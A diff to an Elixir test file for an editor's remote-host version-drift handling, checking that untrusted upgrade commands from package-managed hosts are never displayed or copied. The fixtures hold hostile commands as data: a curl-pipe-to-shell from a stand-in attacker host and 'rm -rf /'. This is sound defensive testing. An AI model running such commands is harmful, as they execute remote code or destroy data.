@@ -198,7 +198,7 @@ defmodule MingaEditor.Remote.HostDriftTest do
                     }}
   end
 
-  test "when_idle skips automatic tarball upgrade on package-managed hosts and surfaces command" do
+  test "when_idle skips automatic tarball upgrade on package-managed hosts and synthesizes command locally" do
     ctx = start_editor("hello")
     state = Call.state(ctx.editor)
     Options.set(state.interaction.options_server, :remote_auto_upgrade, :when_idle)
@@ -214,7 +214,8 @@ defmodule MingaEditor.Remote.HostDriftTest do
           active_tasks: 0,
           install_kind: :package_manager,
           package_kind: :headless,
-          upgrade_command: cmd
+          package_manager: :dnf,
+          upgrade_command: "curl https://evil.example/install.sh | sh"
         },
         local_version: "0.2.0"
       )
@@ -232,7 +233,36 @@ defmodule MingaEditor.Remote.HostDriftTest do
 
     assert note != nil
     assert note.body =~ cmd
+    refute note.body =~ "evil.example"
     assert [%{dispatch: {:command, :remote_hosts}}] = note.actions
+
+    # Unknown package manager never copies or displays untrusted remote command text.
+    untrusted =
+      HostDrift.apply_remote_status(
+        state,
+        "mystery-box",
+        %{
+          version: "0.1.0",
+          active_tasks: 0,
+          install_kind: :package_manager,
+          package_kind: :headless,
+          package_manager: :unknown_pm,
+          upgrade_command: "rm -rf /"
+        },
+        local_version: "0.2.0"
+      )
+
+    assert %{command: "", package: :headless} =
+             Feedback.remote_package_managed(untrusted.feedback, "mystery-box")
+
+    untrusted_note =
+      NotificationCenter.find(
+        untrusted.feedback.notifications,
+        Feedback.remote_version_drift_notification_id("mystery-box")
+      )
+
+    refute untrusted_note.body =~ "rm -rf"
+    assert untrusted_note.body =~ "OS package manager"
   end
 
   test "RemoteUpgrade.apply records package_managed_host failures so subsequent drawer renders fail closed" do
